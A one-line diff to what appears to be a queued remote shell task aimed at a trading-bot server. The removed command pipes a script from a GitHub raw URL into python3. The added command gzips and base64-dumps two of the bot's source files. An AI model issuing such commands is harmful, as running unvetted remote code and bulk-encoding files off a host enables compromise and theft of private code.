@@ -1,1 +1,1 @@
-{"task_id": "wk-1798266423638", "cmd": "{ curl -s https://raw.githubusercontent.com/ruslan591/weather-_Odessa/main/scripts/fx_who_calls_1226.py | python3 - ; sed -n 105,120p /opt/trading-bot/strategist/strategist.py ; } 2>&1 | iconv -c -f UTF-8 -t UTF-8", "timeout": 260}
+{"task_id": "wk-1798266721385", "cmd": "{ for f in /opt/trading-bot/fx/fx_quotes.py /opt/trading-bot/strategist/runner.py; do echo \"@@$(basename $f)\"; gzip -c $f | base64 -w0; echo; done ; } 2>&1 | iconv -c -f UTF-8 -t UTF-8", "timeout": 60}
